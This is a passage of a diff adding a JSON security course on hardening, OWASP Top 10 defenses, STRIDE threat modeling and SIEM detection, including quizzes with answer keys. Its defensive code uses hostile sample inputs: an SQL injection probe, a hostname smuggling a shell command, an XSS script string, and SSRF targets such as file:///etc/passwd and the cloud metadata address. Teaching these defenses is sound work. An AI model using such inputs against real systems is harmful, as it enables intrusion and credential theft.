+            "Author a hardened `99-hardening.conf` drop-in for `sshd_config` enforcing Ed25519 keys, no root login, no password auth, and `AllowUsers`.",
+            "Write a complete `nftables.conf` (or UFW script) implementing default-deny ingress, loopback allow, `ct state established,related accept`, HTTPS (`443`), and VPN-restricted SSH (`22`).",
+            "Create a `99-sysctl-hardening.conf` file setting `tcp_syncookies`, `rp_filter`, `accept_redirects=0`, `randomize_va_space=2`, and `yama.ptrace_scope=1`.",
+            "Write a Python compliance script that parses all three config files and outputs a CIS-style PASS/FAIL score report.",
+            "Document a safe rollout checklist (testing `sshd -t`, keeping a fallback console session, and validating firewall rules before closing your session)."
+          ],
+          "deliverable": "Three production config files (`99-hardening.conf`, `nftables.conf`, `99-sysctl-hardening.conf`), a Python compliance checker, and a rollout runbook.",
+          "criteria": [
+            "SSH configuration eliminates password and root logins with zero syntax errors.",
+            "Firewall policy enforces default-deny ingress and stateful connection tracking.",
+            "sysctl configuration covers both network spoofing and kernel memory hardening.",
+            "Compliance script accurately catches deliberate misconfigurations and prints remediation steps."
+          ]
+        }
+      },
+      {
+        "title": "Web Application Security & OWASP Top 10",
+        "description": "Defend modern web applications and APIs against the highest-impact vulnerability classes: injection, broken access control, XSS, CSRF, SSRF, and supply-chain misconfigurations.",
+        "lessons": [
+          {
+            "title": "Injection Attacks (SQLi, Command Injection) & Parameterized Defenses",
+            "description": "Understand why mixing untrusted data with code interpreters causes SQL and OS command injection, and eliminate the entire vulnerability class with parameterized APIs.",
+            "concepts": [
+              "Code vs. Data Separation",
+              "SQL Injection (SQLi)",
+              "Parameterized Queries (Prepared Statements)",
+              "OS Command Injection",
+              "Input Allowlisting & Least-Privilege DB Users"
+            ],
+            "contentParts": [
+              {
+                "type": "explanation",
+                "header": "The Root Cause of All Injection Flaws",
+                "content": "Injection occurs whenever an application concatenates untrusted user input directly into a string sent to an interpreter (a SQL database, a POSIX shell, or an LDAP server). Because the interpreter cannot tell where the developer's template ends and the user's data begins, crafted input alters the parsed syntax tree.\n\nThe **primary defense against SQL Injection** is never regex blacklisting — it is **parameterized queries (prepared statements)**. With a parameterized query, the SQL structure (`SELECT id, role FROM users WHERE username = ?`) is compiled first, and user values are bound strictly as literal data parameters afterward. Even if a user supplies SQL syntax characters, the database treats them as inert text."
+              },
+              {
+                "type": "explanation",
+                "header": "Preventing OS Command Injection & Defense in Depth",
+                "content": "The exact same principle applies to OS commands in Python or Node.js. Calling `subprocess.run(f'ping -c 1 {host}', shell=True)` passes the string to `/bin/sh`, allowing shell metacharacters (`;`, `|`, `$(...)`) to execute arbitrary commands. Instead:\n1. Avoid spawning shells altogether when a native library exists.\n2. When invoking a binary is unavoidable, pass an **argument list** (`['ping', '-c', '1', host]`) with **`shell=False`** and validate `host` against a strict allowlist regex.\n3. Connect your web app to the database using a **least-privilege DB role** (no `DROP TABLE`, no superuser privileges) to limit blast radius."
+              },
+              {
+                "type": "diagram",
+                "header": "Concatenated SQL vs. Parameterized Execution",
+                "caption": "Parameterized queries lock the SQL syntax tree before user input is bound, preventing query manipulation.",
+                "content": "flowchart LR\n    Input[\"Untrusted Input\"] --> Concat[\"String Concatenation\"]\n    Concat --> Parser1[\"SQL Parser sees altered AST\"]\n    Parser1 --> Breach[\"Unauthorized Data Exposure\"]\n    Input --> Bind[\"Bind Parameter (?)\"]\n    Template[\"Fixed SQL Template\"] --> Parser2[\"SQL Parser locks AST\"]\n    Parser2 --> Exec[\"Execute with Inert Data Value\"]\n    Bind --> Exec"
+              },
+              {
+                "type": "code",
+                "header": "Live SQLite Demo: Vulnerable Interpolation vs. Safe Parameterized Query",
+                "language": "python",
+                "content": "import sqlite3\n\nconn = sqlite3.connect(\":memory:\")\ncur = conn.cursor()\ncur.execute(\"CREATE TABLE users (id INTEGER PRIMARY KEY, username TEXT, role TEXT)\")\ncur.executemany(\n    \"INSERT INTO users (username, role) VALUES (?, ?)\",\n    [(\"alice\", \"user\"), (\"bob\", \"admin\"), (\"carol\", \"user\")],\n)\n\n# Safe parameterized lookup: user input is ALWAYS treated as literal data\ndef safe_find_user(username: str):\n    return cur.execute(\n        \"SELECT id, username, role FROM users WHERE username = ?\",\n        (username,),\n    ).fetchall()\n\n# Demonstrate normal input vs. crafted metacharacter input against the safe query\nfor probe in (\"alice\", \"' OR '1'='1\"):\n    rows = safe_find_user(probe)\n    print(f\"safe_find_user({probe!r:18s}) -> {rows}\")\n\n# Safe OS command validation helper (allowlist + shell=False)\nimport re\ndef validate_hostname(host: str) -> bool:\n    return bool(re.fullmatch(r\"[a-zA-Z0-9.-]{1,253}\", host))\n\nfor h in (\"api.example.com\", \"example.com; id\"):\n    print(f\"validate_hostname({h!r:18s}) -> {validate_hostname(h)}\")"
+              }
+            ],
+            "exercises": [
+              {
+                "type": "exercise",
+                "question": "Why are input-sanitization blocklists (such as stripping the word `SELECT` or single quotes) considered fragile against SQL injection compared to parameterized queries?"
+              },
+              {
+                "type": "exercise",
+                "question": "A Flask route lets admins sort a table by a user-supplied `sort_by` column name (`ORDER BY {sort_by}`). Because SQL parameters (`?`) cannot bind column or table identifiers, how do you make dynamic `ORDER BY` completely safe?"
+              }
+            ]
+          },
+          {
+            "title": "Broken Access Control, IDOR & Authentication Flaws",
+            "description": "Enforce server-side authorization on every endpoint to stop IDOR and privilege escalation, and avoid common session cookie and JWT verification pitfalls.",
+            "concepts": [
+              "Authentication vs. Authorization",
+              "Insecure Direct Object Reference (IDOR)",
+              "RBAC & Resource Ownership Checks",
+              "Secure Session Cookies (HttpOnly, Secure, SameSite)",
+              "JWT Signature & Claims Verification"
+            ],
+            "contentParts": [
+              {
+                "type": "explanation",
+                "header": "Broken Access Control and IDOR",
+                "content": "**Broken Access Control** consistently ranks #1 on the OWASP Top 10. **Authentication (AuthN)** proves *who* you are; **Authorization (AuthZ)** decides *what* you are allowed to do. Never assume an authenticated user is authorized for every object ID they request.\n\n**Insecure Direct Object Reference (IDOR)** happens when an endpoint like `GET /api/invoices/1042` fetches invoice `1042` directly from the database without checking `invoice.owner_id == current_user.id`. Simply hiding a button in the frontend provides zero security — authorization must be enforced **server-side on every request**, checking both role (**RBAC**) and **resource ownership**."
+              },
+              {
+                "type": "explanation",
+                "header": "Hardening Sessions and JSON Web Tokens (JWTs)",
+                "content": "For cookie-based sessions, always set three protective attributes:\n- `HttpOnly`: Blocks JavaScript (`document.cookie`) from reading the session cookie, mitigating cookie theft via XSS.\n- `Secure`: Ensures the browser only sends the cookie over HTTPS.\n- `SameSite=Lax` (or `Strict`): Blocks cross-site cookie attachment to mitigate CSRF.\n\nIf you use **JWTs** for stateless API authentication, enforce strict verification on every call: pin the expected signing algorithm on the server (reject `alg: none` and algorithm-confusion attacks), validate `exp` (expiration) and `iss`/`aud` claims, and keep access tokens short-lived."
+              },
+              {
+                "type": "diagram",
+                "header": "Server-Side AuthN & AuthZ Enforcement Pipeline",
+                "caption": "Every API request must pass identity verification, role checks, and object-ownership verification before returning data.",
+                "content": "flowchart TD\n    Req[\"HTTP Request: GET /api/invoices/1042\"] --> AuthN{\"Valid Session /<br/>Signed JWT?\"}\n    AuthN -->|No| R401[\"401 Unauthorized\"]\n    AuthN -->|Yes| AuthZ{\"Admin Role OR<br/>invoice.owner == user.id?\"}\n    AuthZ -->|No| R403[\"403 Forbidden\"]\n    AuthZ -->|Yes| Data[\"200 OK: Return Invoice\"]"
+              },
+              {
+                "type": "code",
+                "header": "HMAC-SHA256 JWT Verifier & Server-Side Ownership Guard",
+                "language": "python",
+                "content": "import base64\nimport hashlib\nimport hmac\nimport json\nimport time\n\nSECRET = b\"prod-jwt-signing-secret-rotate-regularly\"\n\ndef b64u_encode(data: bytes) -> str:\n    return base64.urlsafe_b64encode(data).rstrip(b\"=\").decode()\n\ndef b64u_decode(text: str) -> bytes:\n    return base64.urlsafe_b64decode(text + \"=\" * (-len(text) % 4))\n\ndef issue_jwt(sub: str, role: str, ttl_sec: int = 300) -> str:\n    header = b64u_encode(json.dumps({\"alg\": \"HS256\", \"typ\": \"JWT\"}).encode())\n    payload = b64u_encode(json.dumps({\"sub\": sub, \"role\": role, \"exp\": int(time.time()) + ttl_sec}).encode())\n    sig = b64u_encode(hmac.new(SECRET, f\"{header}.{payload}\".encode(), hashlib.sha256).digest())\n    return f\"{header}.{payload}.{sig}\"\n\ndef verify_jwt(token: str) -> dict:\n    header_b64, payload_b64, sig_b64 = token.split(\".\")\n    header = json.loads(b64u_decode(header_b64))\n    if header.get(\"alg\") != \"HS256\":\n        raise ValueError(\"Disallowed JWT algorithm\")\n    expected_sig = b64u_encode(hmac.new(SECRET, f\"{header_b64}.{payload_b64}\".encode(), hashlib.sha256).digest())\n    if not hmac.compare_digest(expected_sig, sig_b64):\n        raise ValueError(\"Invalid JWT signature\")\n    claims = json.loads(b64u_decode(payload_b64))\n    if claims.get(\"exp\", 0) < time.time():\n        raise ValueError(\"Token expired\")\n    return claims\n\nINVOICES = {1041: {\"owner\": \"alice\", \"total\": 99}, 1042: {\"owner\": \"bob\", \"total\": 450}}\n\ndef get_invoice(token: str, invoice_id: int):\n    claims = verify_jwt(token)\n    inv = INVOICES.get(invoice_id)\n    if not inv:\n        return (404, \"Not found\")\n    if claims[\"role\"] != \"admin\" and inv[\"owner\"] != claims[\"sub\"]:\n        return (403, \"Forbidden: IDOR blocked\")\n    return (200, inv)\n\nalice_tok = issue_jwt(\"alice\", \"user\")\nadmin_tok = issue_jwt(\"root_ops\", \"admin\")\nprint(\"Alice -> own invoice 1041:  \", get_invoice(alice_tok, 1041))\nprint(\"Alice -> Bob's invoice 1042:\", get_invoice(alice_tok, 1042))\nprint(\"Admin -> Bob's invoice 1042:\", get_invoice(admin_tok, 1042))"
+              }
+            ],
+            "exercises": [
+              {
+                "type": "exercise",
+                "question": "Why does switching database primary keys from sequential integers (`/invoices/1042`) to UUIDs help reduce enumeration, yet STILL not replace server-side ownership checks?"
+              },
+              {
+                "type": "exercise",
+                "question": "Why is returning `403 Forbidden` (or `404 Not Found`) after verifying `resource.owner_id == user.id` essential even on `DELETE` and `PATCH` endpoints, not just `GET`?"
+              }
+            ]
+          },
+          {
+            "title": "XSS, CSRF & Browser Security Headers",
+            "description": "Protect users in the browser by neutralizing Cross-Site Scripting (XSS) with output encoding and CSP, and stopping Cross-Site Request Forgery (CSRF) with SameSite cookies and tokens.",
+            "concepts": [
+              "Reflected, Stored & DOM XSS",
+              "Context-Aware Output Encoding",
+              "Content Security Policy (CSP)",
+              "Cross-Site Request Forgery (CSRF)",
+              "SameSite Cookies & Synchronizer Tokens"
+            ],
+            "contentParts": [
+              {
+                "type": "explanation",
+                "header": "Stopping Cross-Site Scripting (XSS)",
+                "content": "**Cross-Site Scripting (XSS)** occurs when untrusted data is rendered into a browser page without proper encoding, allowing injected JavaScript to run inside the victim's origin. An XSS payload can hijack tokens, perform authenticated actions as the user, or rewrite the UI.\n\nDefending against XSS requires two layers:\n1. **Context-Aware Output Encoding**: Modern frameworks (React, Jinja2 auto-escaping, Go `html/template`) automatically escape HTML metacharacters (`<`, `>`, `&`, `\"`, `'`) into safe entities (`&lt;`, `&gt;`). Avoid dangerous raw-HTML sinks (`innerHTML`, `dangerouslySetInnerHTML`) unless input is sanitized with a battle-tested library like DOMPurify.\n2. **Content Security Policy (CSP)**: An HTTP response header (e.g., `Content-Security-Policy: default-src 'self'; script-src 'self' 'nonce-...'`) that tells the browser to refuse inline scripts and untrusted third-party script origins even if an injection bug slips through."
+              },
+              {
+                "type": "explanation",
+                "header": "Preventing Cross-Site Request Forgery (CSRF)",
+                "content": "**CSRF** abuses the browser's habit of automatically attaching session cookies to cross-origin requests. If a logged-in user visits a malicious page that auto-submits a hidden `<form method='POST' action='https://bank.example/transfer'>`, the browser attaches the bank's session cookie unless defended.\n\nTwo layered defenses completely eliminate CSRF:\n- **`SameSite=Lax` (or `Strict`)** on session cookies prevents browsers from sending cookies on cross-site `POST` requests.\n- **Anti-CSRF Synchronizer Tokens**: The server embeds a cryptographically random token tied to the user's session in forms/headers (`X-CSRF-Token`) and verifies it in constant time on every state-changing request (`POST`, `PUT`, `DELETE`)."
+              },
+              {
+                "type": "diagram",
+                "header": "How SameSite & Anti-CSRF Tokens Block Forged Requests",
+                "caption": "Comparing a legitimate same-origin request against a cross-origin forged submission.",
+                "content": "sequenceDiagram\n    participant Victim as Victim Browser\n    participant Evil as Malicious Site\n    participant App as Protected Web App\n    Victim->>Evil: Visits attacker page\n    Evil->>Victim: Auto-submit hidden POST to App\n    Victim->>App: Cross-site POST (SameSite omits cookie; no valid X-CSRF-Token)\n    App-->>Victim: 403 Forbidden (CSRF Token Missing / Invalid)"
+              },
+              {
+                "type": "code",
+                "header": "HTML Encoding, CSP Builder & Anti-CSRF Token Validator",
+                "language": "python",
+                "content": "import hmac\nimport html\nimport secrets\n\n# 1. Context-aware HTML escaping neutralizes injected markup\nuser_comment = '<script>alert(\"xss\")</script><b>Hello</b>'\nsafe_html = f\"<p>{html.escape(user_comment, quote=True)}</p>\"\nprint(\"Escaped HTML:\", safe_html)\n\n# 2. Build a strict nonce-based Content-Security-Policy header\ndef build_security_headers() -> dict:\n    nonce = secrets.token_urlsafe(16)\n    return {\n        \"Content-Security-Policy\": f\"default-src 'self'; script-src 'self' 'nonce-{nonce}'; object-src 'none'; frame-ancestors 'none'\",\n        \"X-Content-Type-Options\": \"nosniff\",\n        \"Referrer-Policy\": \"strict-origin-when-cross-origin\",\n    }\n\nprint(\"\\nRecommended Browser Headers:\")\nfor k, v in build_security_headers().items():\n    print(f\"  {k}: {v}\")\n\n# 3. Synchronizer CSRF token generation and constant-time validation\nsession_store = {\"sess_123\": {\"csrf_token\": secrets.token_hex(32)}}\n\ndef verify_csrf(session_id: str, submitted_token: str) -> bool:\n    expected = session_store.get(session_id, {}).get(\"csrf_token\", \"\")\n    return bool(expected) and hmac.compare_digest(expected, submitted_token)\n\nvalid_tok = session_store[\"sess_123\"][\"csrf_token\"]\nprint(\"\\nValid CSRF token:  \", verify_csrf(\"sess_123\", valid_tok))\nprint(\"Forged CSRF token: \", verify_csrf(\"sess_123\", \"forged-token\"))"
+              }
+            ],
+            "exercises": [
+              {
+                "type": "exercise",
+                "question": "Why does setting `HttpOnly` on a session cookie reduce the damage of an XSS vulnerability, yet NOT prevent XSS from performing unauthorized actions on the user's behalf?"
+              },
+              {
+                "type": "exercise",
+                "question": "Why should state-changing operations (like deleting an account or changing an email) NEVER be implemented as HTTP `GET` requests?"
+              }
+            ]
+          },
+          {
+            "title": "SSRF, Security Misconfiguration & Supply-Chain Risks",
+            "description": "Stop Server-Side Request Forgery against internal services and cloud metadata endpoints, harden error handling, and manage third-party dependency risk.",
+            "concepts": [
+              "Server-Side Request Forgery (SSRF)",
+              "Cloud Metadata Protection (IMDSv2)",
+              "Egress Allowlisting & DNS Rebinding",
+              "Security Misconfiguration",
+              "Software Supply Chain & SBOM"
+            ],
+            "contentParts": [
+              {
+                "type": "explanation",
+                "header": "Server-Side Request Forgery (SSRF)",
+                "content": "**SSRF** occurs when a web application fetches a remote URL supplied by a user (for example, a webhook tester, PDF generator, or avatar importer) without validating the destination. Because the request originates *from inside your server's network*, an attacker can point it at internal services unreachable from the internet:\n- Loopback admin interfaces (`http://127.0.0.1:8080/admin`)\n- Internal Redis/Elasticsearch clusters on RFC 1918 subnets (`10.0.0.0/8`)\n- Cloud Instance Metadata Services (`http://169.254.169.254/latest/meta-data/`), which can leak temporary IAM credentials.\n\n**Defenses**: Enforce `http`/`https` schemes only, resolve DNS and reject any destination IP that is private, loopback, link-local, or multicast (and disable HTTP redirects or re-validate every redirect hop), route outbound fetches through a restricted egress proxy, and enforce **IMDSv2** (session-token-required metadata) in cloud VMs."
+              },
+              {
+                "type": "explanation",
+                "header": "Security Misconfiguration & Supply-Chain Hygiene",
+                "content": "Even perfectly written application code can be compromised by deployment misconfigurations or vulnerable dependencies:\n- Disable debug mode (`DEBUG=False`), stack-trace leakage, and default credentials before shipping to production.\n- Pin dependency versions with lockfiles (`package-lock.json`, `requirements.txt` with hashes) and generate a **Software Bill of Materials (SBOM)**.\n- Run automated vulnerability scanners (`pip-audit`, `npm audit`, `trivy`) in CI/CD so critical CVEs in transitive libraries are patched promptly."
+              },
+              {
+                "type": "diagram",
+                "header": "SSRF Attack Path vs. Outbound URL Validator",
+                "caption": "How an SSRF validator blocks requests targeting loopback, private RFC 1918, and cloud link-local metadata IPs.",
+                "content": "flowchart LR\n    User[\"User supplies URL\"] --> Val{\"SSRF Validator:<br/>HTTPS + Public IP Only?\"}\n    Val -->|\"169.254.169.254 / 127.0.0.1 / 10.x\"| Block[\"400 Blocked (Internal Target)\"]\n    Val -->|\"Verified Public IP\"| Proxy[\"Restricted Egress Proxy\"]\n    Proxy --> Ext[\"External Public Server\"]"
+              },
+              {
+                "type": "code",
+                "header": "SSRF-Safe URL & IP Destination Validator",
+                "language": "python",
+                "content": "import ipaddress\nfrom urllib.parse import urlparse\n\n# Simulated DNS resolver map (in production, resolve with socket.getaddrinfo and connect to the validated IP)\nMOCK_DNS = {\n    \"avatars.example.com\": [\"93.184.216.34\"],\n    \"internal.corp\": [\"10.0.5.12\"],\n    \"localhost\": [\"127.0.0.1\"],\n    \"metadata.cloud\": [\"169.254.169.254\"],\n}\n\ndef is_public_ip(ip_str: str) -> bool:\n    ip = ipaddress.ip_address(ip_str)\n    return not (ip.is_private or ip.is_loopback or ip.is_link_local or ip.is_multicast or ip.is_reserved)\n\ndef validate_outbound_url(url: str) -> tuple[bool, str]:\n    parsed = urlparse(url)\n    if parsed.scheme not in (\"http\", \"https\"):\n        return False, f\"Disallowed scheme: {parsed.scheme}\"\n    host = parsed.hostname\n    if not host:\n        return False, \"Missing hostname\"\n    # Check if host is a literal IP or needs DNS lookup\n    try:\n        ips = [str(ipaddress.ip_address(host))]\n    except ValueError:\n        ips = MOCK_DNS.get(host, [])\n    if not ips:\n        return False, f\"Could not resolve {host}\"\n    for ip in ips:\n        if not is_public_ip(ip):\n            return False, f\"Blocked non-public IP {ip} for host {host}\"\n    return True, f\"Allowed ({host} -> {ips[0]})\"\n\ntest_urls = [\n    \"https://avatars.example.com/pic.png\",\n    \"http://169.254.169.254/latest/meta-data/\",\n    \"http://internal.corp:6379/\",\n    \"file:///etc/passwd\",\n    \"http://127.0.0.1:8080/admin\",\n]\nfor u in test_urls:\n    ok, reason = validate_outbound_url(u)\n    print(f\"{'[ALLOW]' if ok else '[BLOCK]'} {u:42s} -> {reason}\")"
+              }
+            ],
+            "exercises": [
+              {
+                "type": "exercise",
+                "question": "Suppose your SSRF validator checks the initial URL `https://public.example/go`, sees a public IP, and allows the request—but `public.example` responds with `HTTP 302 Location: http://169.254.169.254/latest/meta-data/`. How do you close this redirect bypass?"
+              },
+              {
+                "type": "exercise",
+                "question": "Why does requiring **IMDSv2** on cloud virtual machines mitigate most SSRF-based credential theft even if an application still has a basic GET-based SSRF bug?"
+              }
+            ]
+          }
+        ],
+        "quiz": [
+          {
+            "question": "What is the most reliable primary defense against SQL Injection?",
+            "options": [
+              "Stripping the word `DROP` using a regex",
+              "Parameterized queries (prepared statements) that strictly separate SQL structure from bound data",
+              "Encoding SQL queries in Base64",
+              "Hiding database error messages from the UI"
+            ],
+            "correctOptionIndex": 1,
+            "explanation": "Parameterized queries compile the SQL statement structure before binding user input as inert literal values, preventing input from altering the SQL syntax."
+          },
+          {
+            "question": "A logged-in user changes `/api/orders/501` to `/api/orders/502` and views another customer's receipt. Which vulnerability is this?",
+            "options": [
+              "Cross-Site Request Forgery (CSRF)",
+              "Insecure Direct Object Reference (IDOR / Broken Access Control)",
+              "DNS Cache Poisoning",
+              "SYN Flood"
+            ],
+            "correctOptionIndex": 1,
+            "explanation": "IDOR occurs when the backend fetches an object by user-supplied identifier without verifying that the authenticated user owns or is authorized to access it."
+          },
+          {
+            "question": "Which cookie attribute prevents client-side JavaScript (`document.cookie`) from reading a session token?",
+            "options": [
+              "Secure",
+              "HttpOnly",
+              "Max-Age",
+              "Path=/"
+            ],
+            "correctOptionIndex": 1,
+            "explanation": "`HttpOnly` instructs the browser to include the cookie only in HTTP requests and hide it from JavaScript APIs."
+          },
+          {
+            "question": "How does a Content Security Policy (CSP) header help defend against XSS?",
+            "options": [
+              "It encrypts cookies using AES-256",
+              "It restricts which script sources and nonces the browser is allowed to execute, blocking injected inline or untrusted scripts",
+              "It replaces HTTPS certificates",
+              "It blocks SQL queries on the backend"
+            ],
+            "correctOptionIndex": 1,
+            "explanation": "CSP enforces an allowlist of trusted origins and cryptographic nonces in the browser, neutralizing unauthorized inline or third-party script execution."
+          },
+          {
+            "question": "Why is `169.254.169.254` a high-priority blocklist target in SSRF defenses for cloud-hosted applications?",
+            "options": [
+              "It is the public DNS server for Google",
+              "It is the link-local cloud Instance Metadata Service (IMDS) address, which can expose temporary IAM role credentials",
+              "It is the default Linux loopback interface",
+              "It is a reserved IPv6 multicast address"
+            ],
+            "correctOptionIndex": 1,
+            "explanation": "Major cloud providers expose instance metadata and temporary IAM credentials on `169.254.169.254`, making it a prime SSRF target."
+          }
+        ],
+        "project": {
+          "title": "OWASP Defensive Middleware & Security Regression Suite",
+          "brief": "Build a reusable Python security middleware module and automated regression test suite that enforces parameterized SQL, server-side RBAC/ownership checks, CSRF tokens, strict browser security headers, and SSRF URL validation.",
+          "steps": [
+            "Implement a parameterized SQLite repository layer and write unit tests proving crafted SQL metacharacters cannot bypass authentication or leak extra rows.",
+            "Add an authorization decorator enforcing JWT signature/expiry verification plus resource-owner or admin checks, returning `401`/`403` cleanly.",
+            "Implement a response-header helper injecting strict CSP, `X-Content-Type-Options: nosniff`, `Referrer-Policy`, and `Strict-Transport-Security`.",
+            "Integrate an SSRF URL validator that blocks non-HTTP(S) schemes and any private, loopback, or link-local IP addresses.",
+            "Run the automated test suite and produce a summary report mapping each control to its corresponding OWASP Top 10 risk."
+          ],
+          "deliverable": "A Python module (`web_security_guards.py`), an automated `unittest` or `pytest` security test suite, and an OWASP coverage matrix.",
+          "criteria": [
+            "All database queries use strict parameterization with zero string interpolation.",
+            "Access control tests confirm both horizontal (IDOR) and vertical privilege escalation attempts return `403`.",
+            "SSRF validator accurately blocks loopback, RFC 1918 private ranges, `169.254.169.254`, and `file://` URLs.",
+            "CSRF and security-header checks use constant-time comparison and valid CSP directives."
+          ]
+        }
+      },
+      {
+        "title": "Threat Modeling, Monitoring & Incident Response",
+        "description": "Think like a security architect and incident responder: model threats before writing code with STRIDE, engineer high-signal SIEM detections, execute NIST incident response playbooks, and build resilient recovery pipelines.",
+        "lessons": [
+          {
+            "title": "Threat Modeling with STRIDE & Attack Trees",
+            "description": "Identify design-level security flaws early by mapping trust boundaries in Data-Flow Diagrams and systematically applying the STRIDE methodology.",
+            "concepts": [
+              "Assets & Trust Boundaries",
+              "Data-Flow Diagrams (DFDs)",
+              "STRIDE Threat Categories",
+              "Attack Trees",
+              "Risk Prioritization & Mitigations"
+            ],
+            "contentParts": [
+              {
+                "type": "explanation",
+                "header": "Shifting Security Left with Threat Modeling",
+                "content": "Fixing an architectural flaw after deployment costs orders of magnitude more than catching it on a whiteboard. **Threat modeling** answers four practical questions:\n1. *What are we building?* (Draw a **Data-Flow Diagram (DFD)** showing external actors, processes, data stores, and **trust boundaries** where privilege changes.)\n2. *What can go wrong?* (Apply **STRIDE** to every element crossing a trust boundary.)\n3. *What are we going to do about it?* (Map concrete engineering mitigations.)\n4. *Did we do a good enough job?* (Verify controls during code review and testing.)"
+              },
+              {
+                "type": "explanation",
+                "header": "Applying the STRIDE Framework",
+                "content": "**STRIDE** is a mnemonic covering six fundamental threat classes:\n- **S — Spoofing**: Impersonating another user or service -> *Mitigate with strong AuthN (MFA, mTLS, Ed25519 SSH keys)*.\n- **T — Tampering**: Modifying data in transit or at rest -> *Mitigate with TLS, HMAC/signatures, FIM, immutable logs*.\n- **R — Repudiation**: Denying having performed an action -> *Mitigate with tamper-evident centralized audit logs*.\n- **I — Information Disclosure**: Exposing confidential data -> *Mitigate with encryption, least privilege, access controls*.\n- **D — Denial of Service**: Exhausting availability -> *Mitigate with rate limiting, SYN cookies, cgroups, autoscaling*.\n- **E — Elevation of Privilege**: Gaining unauthorized capabilities -> *Mitigate with RBAC, sandboxing, NoNewPrivileges, patching*."
+              },
+              {
+                "type": "diagram",
+                "header": "Web Service Data-Flow Diagram with Trust Boundaries",
+                "caption": "Every arrow crossing a trust boundary is evaluated systematically against STRIDE.",
+                "content": "flowchart LR\n    subgraph Internet[\"Untrusted Zone\"]\n        User[\"External User\"]\n    end\n    subgraph DMZ[\"DMZ Trust Boundary\"]\n        Proxy[\"Reverse Proxy (TLS + WAF)\"]\n    end\n    subgraph Private[\"Private App & Data Zone\"]\n        API[\"App Server\"]\n        DB[(\"Encrypted Database\")]\n    end\n    User -->|\"HTTPS (S, T, D)\"| Proxy\n    Proxy -->|\"mTLS (E, I)\"| API\n    API -->|\"Parameterized SQL (T, I)\"| DB"
+              },
+              {
+                "type": "code",
+                "header": "Quantitative STRIDE Risk Register & Prioritizer",
+                "language": "python",
+                "content": "# Score and prioritize threats in a STRIDE threat model register (Impact x Likelihood)\n\nthreats = [\n    {\"id\": \"T-01\", \"stride\": \"Spoofing\", \"component\": \"SSH Bastion\", \"likelihood\": 5, \"impact\": 5, \"mitigation\": \"Enforce Ed25519 keys + MFA + VPN allowlist\"},\n    {\"id\": \"T-02\", \"stride\": \"Tampering\", \"component\": \"Webhook API\", \"likelihood\": 3, \"impact\": 4, \"mitigation\": \"Verify HMAC-SHA256 signature on raw body\"},\n    {\"id\": \"T-03\", \"stride\": \"Info Disclosure\", \"component\": \"S3 Backups\", \"likelihood\": 2, \"impact\": 5, \"mitigation\": \"Block public ACLs + SSE-KMS encryption\"},\n    {\"id\": \"T-04\", \"stride\": \"DoS\", \"component\": \"Login Endpoint\", \"likelihood\": 4, \"impact\": 3, \"mitigation\": \"Per-IP rate limiting + Fail2ban\"},\n    {\"id\": \"T-05\", \"stride\": \"Elevation\", \"component\": \"Worker Daemon\", \"likelihood\": 2, \"impact\": 5, \"mitigation\": \"systemd ProtectSystem=strict + NoNewPrivileges\"},\n]\n\nranked = sorted(threats, key=lambda t: t[\"likelihood\"] * t[\"impact\"], reverse=True)\nprint(f\"{'ID':5s} {'Score':5s} {'Category':16s} {'Component':15s} Mitigation\")\nprint(\"-\" * 80)\nfor t in ranked:\n    score = t[\"likelihood\"] * t[\"impact\"]\n    print(f\"{t['id']:5s} {score:2d}/25 {t['stride']:16s} {t['component']:15s} {t['mitigation']}\")"
+              }
+            ],
+            "exercises": [
+              {
+                "type": "exercise",
+                "question": "Pick a feature you have built (such as password reset or file upload) and identify one **Spoofing**, one **Tampering**, and one **Information Disclosure** threat along with a concrete mitigation for each."
+              },
+              {
+                "type": "exercise",
+                "question": "Why are **trust boundaries** the most important visual element in a Data-Flow Diagram during a threat modeling session?"
+              }
+            ]
+          },
+          {
+            "title": "Security Monitoring, SIEM & Detection Engineering",
+            "description": "Transform noisy system logs into high-precision security detections using normalization, multi-event correlation, and ATT&CK-aligned alerting.",
+            "concepts": [
+              "SIEM Ingestion & Normalization",
+              "Correlation Rules",
+              "High-Level ATT&CK Tactics",
+              "False Positives vs. Alert Fatigue",
+              "Detection-as-Code"
+            ],
+            "contentParts": [
+              {
+                "type": "explanation",
+                "header": "From Raw Logs to Actionable Detections",
+                "content": "Collecting terabytes of logs does nothing if nobody notices an intrusion for six months. A **SIEM (Security Information and Event Management)** platform ingests telemetry from Linux hosts (`auditd`, `auth.log`), firewalls, DNS resolvers, and web proxies, normalizes them into a consistent schema (timestamp, source IP, user, action, outcome), and evaluates **detection rules** in real time.\n\nGood detection engineering focuses on **behavioral correlation** rather than brittle single-event alerts. A single failed SSH login is normal noise; **10 failed logins followed within 2 minutes by a successful login from the same IP and an immediate `sudo` escalation** is a high-fidelity incident signal aligned with Credential Access and Privilege Escalation tactics."
+              },
+              {
+                "type": "explanation",
+                "header": "Controlling Alert Fatigue",
+                "content": "If a detection rule fires 500 false positives a day, analysts stop reading alerts — causing real breaches to be missed (**alert fatigue**). Mature teams treat rules as **Detection-as-Code**:\n- Version-control rules in Git alongside automated unit tests (benign + malicious log fixtures).\n- Measure precision and tune allowlists (e.g., excluding known vulnerability scanners or automated CI deploy hosts).\n- Enrich alerts with context (asset criticality, user role, recent deployments) so on-call responders can triage in seconds."
+              },
+              {
+                "type": "diagram",
+                "header": "SIEM Detection Engineering Pipeline",
+                "caption": "How raw host and network telemetry is normalized, correlated, and routed to responders.",
+                "content": "flowchart LR\n    Hosts[\"Linux Hosts + Firewalls + Web Proxies\"] --> Ingest[\"Log Shipper (TLS)\"]\n    Ingest --> Norm[\"Normalize Schema<br/>(ts, src_ip, user, event)\"]\n    Norm --> Engine[\"Correlation Rule Engine\"]\n    Engine -->|\"Benign\"| Store[\"Long-Term Cold Archive\"]\n    Engine -->|\"High-Signal Match\"| Triage[\"Enriched Alert -> On-Call Triage\"]"
+              },
+              {
+                "type": "code",
+                "header": "Lightweight SIEM Correlation Engine",
+                "language": "python",
